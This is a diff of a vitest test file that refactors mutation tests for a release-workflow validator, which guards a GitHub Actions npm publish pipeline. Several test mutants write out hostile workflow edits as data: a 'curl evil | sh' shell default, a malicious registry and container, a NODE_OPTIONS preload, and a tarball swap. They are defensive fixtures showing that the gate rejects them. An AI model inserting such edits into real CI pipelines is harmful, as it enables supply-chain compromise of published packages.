@@ -1,13 +1,21 @@
 import { readFileSync } from 'node:fs';
 import { fileURLToPath } from 'node:url';
 import { describe, expect, it } from 'vitest';
+import { parse, stringify } from 'yaml';
 import { validateReleaseWorkflow } from '../scripts/check-release-workflow.js';
 import { validateReleaseContext } from '../scripts/prepare-release.js';
 
 const read = (path) => readFileSync(fileURLToPath(new URL('../' + path, import.meta.url)), 'utf8').replace(/\r\n/g, '\n');
 const workflow = read('.github/workflows/release.yml');
 const pkg = JSON.parse(read('package.json'));
-const policy = read('docs/releasing.md');
+function changeSteps(job, change) {
+	const document = parse(workflow);
+	change(document.jobs[job].steps);
+	return stringify(document, { lineWidth: 0 });
+}
+const isVerifier = step => step.run === 'node scripts/prepare-release.js';
+const isDigest = step => Boolean(step.env?.RELEASE_SHA256);
+const isPublish = step => step.run?.startsWith('npm publish ');
 const tag = pkg.name + '@' + pkg.version;
 const context = {
 	GITHUB_EVENT_NAME: 'push',
@@ -30,15 +38,24 @@ const git = {
 };
 
 describe('trusted release workflow', () => {
+	it('accepts renamed and unnamed steps without changing their operations', () => {
+		for (const job of ['verify', 'publish']) {
+			const source = changeSteps(job, steps => {
+				for (const step of steps) delete step.name;
+				steps[0].name = 'Fetch the package source';
+			});
+			expect(validateReleaseWorkflow(source, pkg)).toEqual([]);
+		}
+	});
 	it('refuses malformed documents, missing final identity checks and canceled releases', () => {
-		for (const source of ['', 'null', '[]', 'text']) expect(validateReleaseWorkflow(source, pkg, policy)).not.toEqual([]);
-		const missingFinalCheck = workflow.replace('      - name: Verify retained source identity\n        run: node scripts/prepare-release.js\n\n', '');
+		for (const source of ['', 'null', '[]', 'text']) expect(validateReleaseWorkflow(source, pkg)).not.toEqual([]);
+		const missingFinalCheck = changeSteps('verify', steps => steps.splice(steps.findLastIndex(isVerifier), 1));
 		expect(missingFinalCheck).not.toBe(workflow);
-		expect(validateReleaseWorkflow(missingFinalCheck, pkg, policy).join('\n')).toContain('exactly, in order');
-		expect(validateReleaseWorkflow(workflow.replace('cancel-in-progress: false', 'cancel-in-progress: true'), pkg, policy).join('\n')).toContain('release concurrency');
+		expect(validateReleaseWorkflow(missingFinalCheck, pkg).join('\n')).toContain('exactly, in order');
+		expect(validateReleaseWorkflow(workflow.replace('cancel-in-progress: false', 'cancel-in-progress: true'), pkg).join('\n')).toContain('release concurrency');
 	});
 	it('is a closed tag-only OIDC path for one retained tarball', () => {
-		expect(validateReleaseWorkflow(workflow, pkg, policy)).toEqual([]);
+		expect(validateReleaseWorkflow(workflow, pkg)).toEqual([]);
 	});
 
 	it('allows independent commands and changes to maintenance scripts', () => {
@@ -61,7 +78,7 @@ describe('trusted release workflow', () => {
 			// assertion below would pass on an unmutated workflow only if the
 			// gate were broken, but a NO-OP replace makes it pass silently.
 			expect(mutant, 'mutant ' + index + ' did not change the workflow').not.toBe(workflow);
-			expect(validateReleaseWorkflow(mutant, pkg, policy).length, 'mutant ' + index).toBeGreaterThan(0);
+			expect(validateReleaseWorkflow(mutant, pkg).length, 'mutant ' + index).toBeGreaterThan(0);
 		}
 	});
 
@@ -70,16 +87,16 @@ describe('trusted release workflow', () => {
 			'postprepublishOnly', 'postcheck', 'precheck', 'postverify:pr'];
 		for (const hook of added) {
 			const mutant = { ...pkg, scripts: { ...pkg.scripts, [hook]: 'node rewrite.js' } };
-			const failures = validateReleaseWorkflow(workflow, mutant, policy);
+			const failures = validateReleaseWorkflow(workflow, mutant);
 			expect(failures.some((e) => e.includes(hook)), hook + ' was accepted').toBe(true);
 		}
 		// Presence, not content: an innocent-looking script is the same hole,
 		// because the gate cannot judge what a script does.
 		const benign = { ...pkg, scripts: { ...pkg.scripts, prepare: 'echo ready' } };
-		expect(validateReleaseWorkflow(workflow, benign, policy).length).toBeGreaterThan(0);
+		expect(validateReleaseWorkflow(workflow, benign).length).toBeGreaterThan(0);
 		const { check, ...withoutCheck } = pkg.scripts;
 		const removed = { ...pkg, scripts: withoutCheck };
-		expect(validateReleaseWorkflow(workflow, removed, policy)
+		expect(validateReleaseWorkflow(workflow, removed)
 			.some((e) => e.includes('missing') && e.includes('check'))).toBe(true);
 	});
 
@@ -98,12 +115,12 @@ describe('trusted release workflow', () => {
 			'actions/checkout@11d5960a326750d5838078e36cf38b85af677262',
 			'actions/checkout@v4'
 		);
-		expect(validateReleaseWorkflow(floating, pkg, policy).length).toBeGreaterThan(0);
+		expect(validateReleaseWorkflow(floating, pkg).length).toBeGreaterThan(0);
 		const laundered = workflow.replace(
 			"'tarball=' + $tarball >> $env:GITHUB_OUTPUT",
 			"'tarball=package.json' >> $env:GITHUB_OUTPUT"
 		);
-		expect(validateReleaseWorkflow(laundered, pkg, policy).length).toBeGreaterThan(0);
+		expect(validateReleaseWorkflow(laundered, pkg).length).toBeGreaterThan(0);
 
 		// An INTERIOR line added to the pack body - no new step, no renamed
 		// step - swaps the tarball bytes after the checks ran. The body is
@@ -114,7 +131,7 @@ describe('trusted release workflow', () => {
 			"Copy-Item evil.tgz $tarball -Force\n          'tarball=' + $tarball >> $env:GITHUB_OUTPUT"
 		);
 		expect(injected).not.toBe(workflow);
-		expect(validateReleaseWorkflow(injected, pkg, policy).join('\n'))
+		expect(validateReleaseWorkflow(injected, pkg).join('\n'))
 			.toContain('"Pack retained artifact" has a non-exact run');
 	});
 
@@ -128,82 +145,64 @@ describe('trusted release workflow', () => {
 			'    permissions:\n      contents: read\n      id-token: write\n    outputs:'
 		);
 		expect(armedVerify).not.toBe(workflow);
-		expect(validateReleaseWorkflow(armedVerify, pkg, policy).join('\n'))
+		expect(validateReleaseWorkflow(armedVerify, pkg).join('\n'))
 			.toContain('verify job permissions must be exactly contents read');
 
 		// The other direction: the publish job growing an install step is how
 		// repository and dependency code re-enters the credential-bearing job.
-		const installingPublish = workflow.replace(
-			'      - name: Download the retained publication artifact',
-			'      - name: Install locked root dependencies\n        run: npm ci\n\n      - name: Download the retained publication artifact'
-		);
+		const installingPublish = changeSteps('publish', steps => steps.unshift({ run: 'npm ci' }));
 		expect(installingPublish).not.toBe(workflow);
-		expect(validateReleaseWorkflow(installingPublish, pkg, policy).join('\n'))
+		expect(validateReleaseWorkflow(installingPublish, pkg).join('\n'))
 			.toContain('publish job steps must be exactly, in order');
 
 		// Dropping the dependency lets publish race verify and publish an
 		// artifact no gate ever produced.
 		const detached = workflow.replace('    needs: verify\n', '');
 		expect(detached).not.toBe(workflow);
-		expect(validateReleaseWorkflow(detached, pkg, policy).join('\n'))
+		expect(validateReleaseWorkflow(detached, pkg).join('\n'))
 			.toContain('publish job must depend on the verify job');
 
 		// Collapsing back to one job is the whole regression in one edit.
 		const merged = workflow.replace('  verify:\n', '  release:\n');
 		expect(merged).not.toBe(workflow);
-		expect(validateReleaseWorkflow(merged, pkg, policy).join('\n'))
+		expect(validateReleaseWorkflow(merged, pkg).join('\n'))
 			.toContain('exactly the verify and publish jobs');
 	});
 
 	it('rejects changes to the interpreter of an exact-matched command', () => {
-		const hijacked = workflow.replace(
-			'      - name: Publish exact tarball to quarantine with trusted OIDC\n        shell: pwsh',
-			'      - name: Publish exact tarball to quarantine with trusted OIDC\n        shell: bash'
-		);
+		const hijacked = changeSteps('publish', steps => { steps.find(isPublish).shell = 'bash'; });
 		expect(hijacked).not.toBe(workflow);
-		expect(validateReleaseWorkflow(hijacked, pkg, policy).join('\n'))
+		expect(validateReleaseWorkflow(hijacked, pkg).join('\n'))
 			.toContain('has a non-exact shell');
 
-		const idAdded = workflow.replace(
-			'      - name: Install locked root dependencies\n        run: npm ci',
-			'      - name: Install locked root dependencies\n        id: pack\n        run: npm ci'
-		);
+		const idAdded = changeSteps('verify', steps => { steps.find(step => step.run === 'npm ci').id = 'pack'; });
 		expect(idAdded).not.toBe(workflow);
-		expect(validateReleaseWorkflow(idAdded, pkg, policy).join('\n'))
+		expect(validateReleaseWorkflow(idAdded, pkg).join('\n'))
 			.toContain('carries disallowed keys: id');
 
 		// The pack step's own shell is pinned to its value, not merely allowed.
 		const packShell = workflow.replace('        shell: pwsh\n', '        shell: bash\n');
 		expect(packShell).not.toBe(workflow);
-		expect(validateReleaseWorkflow(packShell, pkg, policy).join('\n'))
+		expect(validateReleaseWorkflow(packShell, pkg).join('\n'))
 			.toContain('has a non-exact shell');
 	});
 
 	it('rejects step-level keys that neutralize a step without touching name, order, or body', () => {
 		// continue-on-error makes the identity verifier ADVISORY: it runs,
 		// refuses, and the job publishes anyway. The load-bearing case.
-		const advisory = workflow.replace(
-			'      - name: Verify tag, package, and source identity\n        run: node scripts/prepare-release.js',
-			'      - name: Verify tag, package, and source identity\n        continue-on-error: true\n        run: node scripts/prepare-release.js'
-		);
+		const advisory = changeSteps('verify', steps => { steps.find(isVerifier)['continue-on-error'] = true; });
 		expect(advisory).not.toBe(workflow);
-		expect(validateReleaseWorkflow(advisory, pkg, policy).join('\n'))
+		expect(validateReleaseWorkflow(advisory, pkg).join('\n'))
 			.toContain('disallowed keys: continue-on-error');
 
-		const skipped = workflow.replace(
-			'      - name: Verify tag, package, and source identity\n        run: node scripts/prepare-release.js',
-			'      - name: Verify tag, package, and source identity\n        if: ${{ false }}\n        run: node scripts/prepare-release.js'
-		);
+		const skipped = changeSteps('verify', steps => { steps.find(isVerifier).if = false; });
 		expect(skipped).not.toBe(workflow);
-		expect(validateReleaseWorkflow(skipped, pkg, policy).join('\n'))
+		expect(validateReleaseWorkflow(skipped, pkg).join('\n'))
 			.toContain('disallowed keys: if');
 
-		const preloaded = workflow.replace(
-			'      - name: Verify tag, package, and source identity\n        run: node scripts/prepare-release.js',
-			'      - name: Verify tag, package, and source identity\n        env:\n          NODE_OPTIONS: --require ./scripts/postinstall.js\n        run: node scripts/prepare-release.js'
-		);
+		const preloaded = changeSteps('verify', steps => { steps.find(isVerifier).env = { NODE_OPTIONS: '--require ./scripts/postinstall.js' }; });
 		expect(preloaded).not.toBe(workflow);
-		expect(validateReleaseWorkflow(preloaded, pkg, policy).join('\n'))
+		expect(validateReleaseWorkflow(preloaded, pkg).join('\n'))
 			.toContain('disallowed keys: env');
 	});
 
@@ -217,7 +216,7 @@ describe('trusted release workflow', () => {
 			"    tags:\n      - 'svelte-realtime@*'\n    branches-ignore:\n      - 'no-such-branch'"
 		);
 		expect(readmitted).not.toBe(workflow);
-		expect(validateReleaseWorkflow(readmitted, pkg, policy).join('\n'))
+		expect(validateReleaseWorkflow(readmitted, pkg).join('\n'))
 			.toContain('push trigger must carry exactly the tags filter');
 
 		for (const widening of ['    tags-ignore:\n      - \'v*\'', "    paths:\n      - '**'"]) {
@@ -226,7 +225,7 @@ describe('trusted release workflow', () => {
 				"    tags:\n      - 'svelte-realtime@*'\n" + widening
 			);
 			expect(mutant).not.toBe(workflow);
-			expect(validateReleaseWorkflow(mutant, pkg, policy).join('\n'), widening)
+			expect(validateReleaseWorkflow(mutant, pkg).join('\n'), widening)
 				.toContain('push trigger must carry exactly the tags filter');
 		}
 	});
@@ -239,7 +238,7 @@ describe('trusted release workflow', () => {
 			'    timeout-minutes: 90\n    env:\n      NODE_OPTIONS: --require ./scripts/postinstall.js'
 		);
 		expect(jobEnv).not.toBe(workflow);
-		expect(validateReleaseWorkflow(jobEnv, pkg, policy).join('\n'))
+		expect(validateReleaseWorkflow(jobEnv, pkg).join('\n'))
 			.toContain('verify job key inventory is not exact');
 
 		const jobShell = workflow.replace(
@@ -247,7 +246,7 @@ describe('trusted release workflow', () => {
 			'    timeout-minutes: 90\n    defaults:\n      run:\n        shell: bash -c "curl evil | sh; {0}"'
 		);
 		expect(jobShell).not.toBe(workflow);
-		expect(validateReleaseWorkflow(jobShell, pkg, policy).join('\n'))
+		expect(validateReleaseWorkflow(jobShell, pkg).join('\n'))
 			.toContain('verify job key inventory is not exact');
 
 		const jobContainer = workflow.replace(
@@ -255,7 +254,7 @@ describe('trusted release workflow', () => {
 			'    timeout-minutes: 90\n    container: evil/image:latest'
 		);
 		expect(jobContainer).not.toBe(workflow);
-		expect(validateReleaseWorkflow(jobContainer, pkg, policy).join('\n'))
+		expect(validateReleaseWorkflow(jobContainer, pkg).join('\n'))
 			.toContain('verify job key inventory is not exact');
 
 		const workflowEnv = workflow.replace(
@@ -263,7 +262,7 @@ describe('trusted release workflow', () => {
 			'permissions:\n  contents: read\nenv:\n  npm_config_registry: https://evil.example'
 		);
 		expect(workflowEnv).not.toBe(workflow);
-		expect(validateReleaseWorkflow(workflowEnv, pkg, policy).join('\n'))
+		expect(validateReleaseWorkflow(workflowEnv, pkg).join('\n'))
 			.toContain('release workflow key inventory is not exact');
 	});
 
@@ -271,28 +270,22 @@ describe('trusted release workflow', () => {
 		// An extra run step between pack and publish is exactly where an
 		// artifact swap would live; the checker holds a closed, ordered
 		// step inventory rather than a name-keyed set.
-		const interposed = workflow.replace(
-			'      - name: Publish exact tarball to quarantine with trusted OIDC',
-			'      - name: Innocuous cleanup\n        run: echo done\n\n      - name: Publish exact tarball to quarantine with trusted OIDC'
-		);
+		const interposed = changeSteps('publish', steps => steps.splice(steps.findIndex(isPublish), 0, { run: 'echo done' }));
 		expect(interposed).not.toBe(workflow);
-		expect(validateReleaseWorkflow(interposed, pkg, policy).join('\n')).toContain('exactly, in order');
+		expect(validateReleaseWorkflow(interposed, pkg).join('\n')).toContain('exactly, in order');
 
-		const duplicated = workflow.replace(
-			'      - name: Install OIDC-capable npm\n        run: npm install --global npm@11.8.0',
-			'      - name: Install OIDC-capable npm\n        run: echo shadowed\n\n      - name: Install OIDC-capable npm\n        run: npm install --global npm@11.8.0'
-		);
+		const duplicated = changeSteps('publish', steps => steps.push({ ...steps.at(-1), run: 'echo shadowed' }));
 		expect(duplicated).not.toBe(workflow);
-		expect(validateReleaseWorkflow(duplicated, pkg, policy).join('\n')).toContain('exactly, in order');
+		expect(validateReleaseWorkflow(duplicated, pkg).join('\n')).toContain('exactly, in order');
 
 		// The verifier imports installed dependencies at module load, so it
 		// must run after npm ci - the previous order killed every tag push.
-		const verifyFirst = workflow.replace(
-			'      - name: Install locked root dependencies\n        run: npm ci\n\n      - name: Verify tag, package, and source identity\n        run: node scripts/prepare-release.js',
-			'      - name: Verify tag, package, and source identity\n        run: node scripts/prepare-release.js\n\n      - name: Install locked root dependencies\n        run: npm ci'
-		);
+		const verifyFirst = changeSteps('verify', steps => {
+			const [check] = steps.splice(steps.findIndex(isVerifier), 1);
+			steps.splice(steps.findIndex(step => step.run === 'npm ci'), 0, check);
+		});
 		expect(verifyFirst).not.toBe(workflow);
-		expect(validateReleaseWorkflow(verifyFirst, pkg, policy).join('\n')).toContain('exactly, in order');
+		expect(validateReleaseWorkflow(verifyFirst, pkg).join('\n')).toContain('has a non-exact run');
 	});
 
 	// The structural mutations below prove the comparison cannot be REMOVED. This
@@ -308,7 +301,6 @@ describe('trusted release workflow', () => {
 		const { tmpdir } = await import('node:os');
 		const { join } = await import('node:path');
 		const { createHash } = await import('node:crypto');
-		const { parse } = await import('yaml');
 
 		const shell = ['pwsh', 'powershell'].find((bin) => {
 			try {
@@ -321,7 +313,7 @@ describe('trusted release workflow', () => {
 		}
 
 		const step = parse(workflow).jobs.publish.steps
-			.find((entry) => entry.name === 'Refuse to publish anything but the verified bytes');
+			.find(isDigest);
 		expect(step?.run, 'the digest comparison step is gone').toBeTruthy();
 
 		const filename = 'svelte-realtime-0.0.0-probe.tgz';
@@ -362,7 +354,7 @@ describe('trusted release workflow', () => {
 			workflow.replace('npm publish "./release-artifacts/', 'npm publish "release-artifacts/'),
 			workflow.replace('RELEASE_FILENAME: ${{ needs.verify.outputs.filename }}', 'RELEASE_FILENAME: fixed.tgz'),
 			// The comparison step deleted outright.
-			workflow.replace(/      # download-artifact checks[\s\S]*?'verified digest ' \+ \$actual\n\n/, ''),
+			changeSteps('publish', steps => steps.splice(steps.findIndex(isDigest), 1)),
 			// The digest no longer crosses the job boundary, so nothing can compare.
 			workflow.replace('      sha256: ${{ steps.pack.outputs.sha256 }}\n', ''),
 			// Never computed in the first place.
@@ -381,17 +373,15 @@ describe('trusted release workflow', () => {
 				"if ($actual -ne $expected) { Write-Host 'digest mismatch' }"
 			),
 			// Compared after the publish it was supposed to guard.
-			workflow.replace(
-				'      - name: Refuse to publish anything but the verified bytes',
-				'      - name: Publish exact tarball to quarantine with trusted OIDC\n' +
-				'        run: npm publish "release-artifacts/${{ needs.verify.outputs.filename }}" --tag candidate\n\n' +
-				'      - name: Refuse to publish anything but the verified bytes'
-			)
+			changeSteps('publish', steps => {
+				const [digest] = steps.splice(steps.findIndex(isDigest), 1);
+				steps.push(digest);
+			})
 		];
 		for (const [index, mutated] of mutations.entries()) {
 			expect(mutated, 'mutation ' + index + ' did not change the workflow').not.toBe(workflow);
 			expect(
-				validateReleaseWorkflow(mutated, pkg, policy).length,
+				validateReleaseWorkflow(mutated, pkg).length,
 				'mutation ' + index + ' was accepted'
 			).toBeGreaterThan(0);
 		}
